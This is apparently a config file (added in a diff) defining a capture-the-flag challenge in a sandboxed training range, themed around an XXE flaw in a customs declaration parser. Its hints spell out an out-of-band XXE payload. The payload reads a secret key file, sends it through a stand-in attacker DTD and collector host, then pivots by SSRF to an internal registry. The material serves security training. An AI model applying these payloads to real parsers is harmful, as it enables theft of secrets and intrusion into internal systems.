@@ -1,0 +1,49 @@
+contract_version: v1
+id: customs-clearance
+title: Customs Clearance
+zone: downtown-bank
+tier: 3
+difficulty: high
+category: xxe
+unlock:
+  after:
+    - cherry-popper-freight
+runtime:
+  scope: per-player
+  services:
+    app:
+      build: ./app
+      port: 4107
+      public: true
+      host: customs
+  limits:
+    cpu: 0.5
+    memory: 256m
+    egress: none
+keys:
+  - id: k1
+    kind: flag
+    points_tier: high
+    title: Exfiltrate the Customs Key
+    description: The declaration parser resolves external entities but never echoes the document. Use an out-of-band XXE (external DTD + collector) to exfiltrate the customs signing key.
+  - id: k2
+    kind: event
+    event: impact.proven
+    points_tier: high
+    title: Pivot to the Core Registry
+    description: Point the same out-of-band XXE at the internal-only host core-registry.internal, reaching Core's document registry from a public declaration form.
+effects:
+  on_complete:
+    - type: add_money
+      amount: 2800
+    - type: notify
+      message: "Customs cleared the hard way. The declaration parser read a sealed key and then talked to Core's own document registry — the shipping papers were pointing at a Core node all along."
+      level: success
+hints:
+  - cost: 30
+    text: "POST /declare parses your declaration XML with a DOCTYPE and external entities, but the response never echoes the parsed document. In-band XXE will not work — you need an out-of-band channel. The range has no internet, so use the built-in OOB sandbox: PUT /oob/dtd (served as http://attacker.oob.internal/evil.dtd) and GET /oob/log (http://collector.oob.internal/log)."
+  - cost: 60
+    text: "Publish an external DTD with a nested parameter entity: %file reads file:///srv/customs/secret.key, then an entity whose SYSTEM URL is http://collector.oob.internal/log?data=%file; smuggles the file into a request the parser makes. Reference the DTD from your declaration with <!ENTITY % remote SYSTEM \"http://attacker.oob.internal/evil.dtd\"> %remote;. Read the exfiltrated key at GET /oob/log (k1)."
+  - cost: 90
+    text: "For the pivot, keep the same OOB DTD but change %file to SYSTEM \"http://core-registry.internal/node\". The parser fetches Core's internal document registry from the declaration form — an SSRF into Core. Reaching it emits the impact (k2)."
+brief: content/brief.md
